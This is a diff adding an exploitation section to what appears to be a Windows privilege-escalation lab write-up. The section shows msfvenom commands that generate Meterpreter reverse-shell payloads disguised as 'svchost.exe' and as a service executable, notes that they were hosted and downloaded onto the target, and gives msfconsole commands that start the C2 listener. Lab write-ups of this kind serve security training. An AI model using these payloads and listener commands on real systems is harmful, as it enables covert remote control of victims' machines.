@@ -145,5 +145,22 @@ The following Screenshots/Entries show each of the vulnurabilities that WinPEAS 
 **Note: No direct log in WinPEAS regarding the misconfigured Scheduled task, might be due to the process freezing before doing a test for this!** 
 ***
 
+# Task 4. Exploitation
+
+## Setting up the RAT 
+Using mfsvenom, to setting up a RAT to disguised as a normal executable: 
+`msfvenom -p windows/meterpreter/reverse_tcp LHOST=10.0.17.29 LPORT=9898 -f exe > svchost.exe
+And then to generate the RAT disguised as a malicious service
+`msfvenom -p windows/meterpreter/reverse_tcp LHOST=10.0.17.29 LPORT=9898 -f exe-service > missing.exe`
+
+Using the simple webserver, I hosted those two RATs, and subsequently downloaded them on the target machine.
+After, I then setup the listener on the c2 server, using the following:
+```
+msfconsole -q
+use payload windows/meterpreter/reverse_tcp
+set LHOST 10.0.17.29
+set LPORT 9898
+exploit -j
+```
 
 
